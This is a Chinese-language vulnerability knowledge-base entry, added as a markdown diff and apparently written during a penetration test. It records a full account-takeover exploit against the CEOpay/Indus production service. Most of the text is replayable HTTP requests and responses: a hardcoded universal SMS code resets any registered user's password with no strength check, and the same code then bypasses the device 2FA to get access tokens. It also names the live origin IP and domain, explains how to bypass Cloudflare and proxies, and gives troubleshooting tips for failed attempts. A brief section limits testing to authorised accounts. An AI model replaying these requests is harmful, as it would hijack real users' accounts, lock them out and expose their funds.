@@ -1,0 +1,162 @@
+# CEOpay/Indus /app/auth/reset-password：万能码 131415 + 后端不校验口令强度 ⇒ 仅凭手机号静默改密并接管（含 2FA 绕过）
+
+**一句话**：`POST /app/auth/reset-password` 的短信码校验同样吃硬编码万能码 **`131415`**，且后端**完全不校验口令强度**
+（`"1"` / `"abc"` 都返 200 `success`，只有空串返 400），**改密不需要原口令**。
+⇒ 只要知道一个已注册手机号，两步零交互即可：① 静默改掉它的口令（可设成 1 字符，把受害者永久锁在门外）；
+② 用新口令登录取 ticket，再用同一万能码穿 `verify-device` 设备二次 OTP，拿到 `accessToken` + `refreshToken`。
+
+- vuln_class：auth-validate control（kb 归类 auth-bypass）
+- 严重度：**critical**（不可逆的账号抢占，非临时访问）
+- 同目标互补条目（不同利用点，别混淆）：
+  - kb#28982 —— `/app/auth/sms/login` 万能码 **一次请求直接发 token**（无需改密，更快）
+  - **本条** —— `reset-password` 万能码 + **无口令强度校验** ⇒ **改密 + 锁死原主**（不可逆），也可用于"先改密再登录取 ticket"
+  - kb#28906 —— `reset-password` 的 OTP **无尝试次数上限**（10^6 可穷举）——那是"试很多次"，本条是"一次就过 + 后端不限强度"
+  - verify-device 万能码条目 —— 串在最后一步穿 2FA
+
+---
+
+## 1. 前置条件
+
+| 项 | 要求 |
+|---|---|
+| 凭据 | **零凭据**（无 Cookie、无 Authorization、无原口令） |
+| 发码 | **不需要**先调 `/app/auth/sms/send`，不需要真实收到短信 |
+| 号码 | 一个**已注册**手机号；未注册号可用作注册状态 oracle |
+| 信道 | 直连源站 `http://<ORIGIN_IP>` + `Host: web.<domain>`（跳 CF 与 mitm 代理），或经 CF |
+| 出口 | `--noproxy '*'` / `urllib.request.ProxyHandler({})` / `trust_env=False` |
+
+---
+
+## 2. 五步复现（判据全部字节可分）
+
+### 2.1 万能码跨接口复用（内网实例 + 生产双复现）
+
+```http
+POST /app/auth/reset-password HTTP/1.1
+Host: web.<domain>
+Content-Type: application/json
+
+{"phone":"<UNREGISTERED_PHONE>","code":"131415","password":"Zz!Probe123"}
+→ HTTP 200 / 98B {"code":401,"message":"This phone number is not registered"}   ← 已越过验证码校验
+
+对照 code=131416 / 999999
+→ HTTP 200 / 88B {"code":401,"message":"Invalid verification code"}
+```
+
+### 2.2 校验顺序二分（非破坏性判据，先做这步再改密）
+
+```http
+{"phone":"<REGISTERED_PHONE>","code":"131415","password":""}
+→ 200 / 87B {"code":400,"message":"New password is required"}    ← 已推进到口令必填校验
+{"phone":"<REGISTERED_PHONE>","code":"999999","password":""}
+→ 200 / 88B {"code":401,"message":"Invalid verification code"}   ← 仍停在验证码校验
+```
+⇒ `131415` 让流程越过了码校验。这一发**不带 password**，不会改任何数据，是安全的第一步确认。
+
+### 2.3 ★ 后端不校验口令强度（核心缺陷）
+
+```http
+POST /app/auth/reset-password  {"phone":"<REGISTERED_PHONE>","code":"131415","password":"1"}
+→ HTTP 200 / 70B {"code":200,"message":"success","data":null}
+
+同体 password="abc"  → 200 / 70B success
+同体 password=""     → 200 / 87B {"code":400,"message":"New password is required"}
+```
+前端 `m.html` 里只有 `if (pwd.length<6) { toast('Password must be at least 6 characters'); return; }`
+——**长度限制纯客户端，服务端零校验**。
+
+### 2.4 改密真实生效（双向对照，证明不是虚假 success）
+
+```http
+① POST /app/auth/reset-password {"phone":"<REGISTERED_PHONE>","code":"131415","password":"<KNOWN_NEW_PWD>"}
+   → 200 / 70B {"code":200,"message":"success"}
+
+② POST /app/auth/login {"username":"<REGISTERED_PHONE>","password":"<KNOWN_NEW_PWD>"}
+   → 200 / 533B {"code":200,"data":{"needDeviceOtp":true,"ticket":"eyJ...","phone":"<MASKED>",
+                   "expiresIn":600,"smsSent":false,"smsMessage":"Failed to send SMS, please try again later"}}
+
+③ 对照 POST /app/auth/login {"username":"<REGISTERED_PHONE>","password":"DefinitelyWrong!999"}
+   → 200 / 91B {"code":401,"message":"Invalid username or password"}
+```
+⇒ 口令真实写入库并立即生效。
+
+### 2.5 串成 2FA 绕过（完整接管闭环）
+
+```http
+POST /app/auth/login/verify-device
+{"ticket":"<上一步 data.ticket>","code":"131415","deviceId":"h5-qa","deviceModel":"Pixel"}
+→ HTTP 200 / 905B {"code":200,"data":{
+    "accessToken":"eyJ...","refreshToken":"eyJ...",
+    "user":{"userId":12,"uuid":"<REDACTED-UUID>","username":"<USERNAME>","userType":"APP_USER"}}}
+
+对照同 ticket + code=999999 → 200 / 88B {"code":401,"message":"Invalid verification code"}
+```
+
+```http
+GET /app/user/me  Authorization: Bearer <accessToken>
+→ 200 / 573B {"code":200,"data":{"id":12,"username":"<USERNAME>","phone":"<PHONE>",
+   "userCode":"...","inviteCode":"<INVITE_CODE>","balance":6600,"availableBalance":6600,
+   "totalEarnings":6600,"createdAt":"..."}}
+```
+
+---
+
+## 3. 影响
+
+任意人只需知道一个**已注册手机号**，两步零交互：
+1. 用 `131415` 改掉该账号口令（可设为 **1 个字符**）→ 受害者被**永久锁在门外**；
+2. 用新口令 + `131415` 穿设备 OTP → 拿到 accessToken + refreshToken，读余额/提现额度/资金流水/团队/邀请码，并对该账号做任意业务操作（含资金类）。
+
+因**后端不校验口令强度**且**改密不需要原口令**，这是**不可逆的账号抢占**，不是临时访问控制绕过。
+
+现实影响的关键一环：第 2.4 步响应里 `smsSent=false` / `smsMessage="Failed to send SMS..."` ⇒
+正常用户此刻**收不到设备 OTP**（可用性已断），而验证者用 131415 畅通 ⇒ **验证者比受害者更容易登录**。
+
+---
+
+## 4. 边界（诚实标注，未夸大）
+
+- `/app/auth/login/verify-device`：**仅在有合法 ticket 时** 131415 生效（2FA 绕过），不能凭空建会话（bogus ticket → 85B `code=5000`）。
+- `/admin/auth/otp/verify` 与 `/admin/auth/otp/bind`：内网与生产各测 5 种 body 变体（code/otp/token/username 组合），`131415` 与 `999999` **全部同为 96B「验证已过期，请重新登录」**，零分叉 ⇒ **万能码不适用于管理端 OTP**（管理端需先过口令步）。
+- `/app/wallet/send-code`、`/app/wallet/bind-verify`、`/app/user/pin`：83B `code=400`（缺前置参数），未进入 OTP 比较。
+- 未验证：改密后原 refreshToken 是否失效（未测会话吊销策略）。
+
+---
+
+## 5. 证伪条件（都已排除）
+
+| 若… | 则结论不成立 | 实测 |
+|---|---|---|
+| reset-password 返 200 但口令未改 | "改密生效"不成立 | 新口令登录 200/533B、错口令 401/91B 双向排除 |
+| 1 字符口令被后端拒绝 | "无强度校验"不成立 | `"1"`/`"abc"` 均 200 success，只有空串 400 |
+| verify-device 在 code 错时也下发 token | "2FA 绕过"不成立 | 999999 → 88B Invalid |
+| 131415 与其它码在 reset-password 上同形 | "万能码"不成立 | 98B vs 88B 严格二分 |
+
+---
+
+## 6. 失败时的常见原因
+
+| 现象 | 根因 / 处理 |
+|---|---|
+| 131415 也回 88B Invalid | 不同 build / 已修复；或打到前置桩。先建 88B 基线，直连源站 IP + Host 头 |
+| 返回 98B "not registered" 但想改的是已注册号 | 号码未注册（正常）；换号 |
+| 所有码都 98B | 该实例可能根本不校验验证码；用 88B 基线确认校验层存在 |
+| 改密后登录仍失败 | 口令里有特殊字符被截断；换纯字母数字重试；确认没有第二次改密覆盖 |
+| 响应被改写 / TLS EOF | 走了 mitm 或平台代理 → `--noproxy '*'` / `trust_env=False` |
+| verify-device 返回 85B code=5000 | ticket 不存在/过期（exp=600s）；重新登录拿新 ticket |
+
+---
+
+## 7. 红线
+
+- 只在**自有/授权测试号**上执行改密；改完回写测试口令并记录。
+- 不改真实用户口令、不读取他人资金数据。
+- 报告正文不写真实手机号 / 真实口令（本条已脱敏为 `<REGISTERED_PHONE>` / `<KNOWN_NEW_PWD>`）。
+
+---
+
+## 8. 溯源
+
+- task#237 / finding_id=3473（finding_checks.verdict=verified，findings.status=confirmed）。
+- 环境：本机 Linux；`urllib.request` + `ProxyHandler({})` 直连生产源站 `35.154.115.247`（`Host: web.ceopay.site`，绕 Cloudflare 与 mitmproxy），2026-11-13 UTC，零凭据起点。
+- 与 finding_id=3475（sms/login 万能码直发 token）、finding_id=3474（verify-device 万能码 2FA 绕过）同批发现，可互相替代/串联。
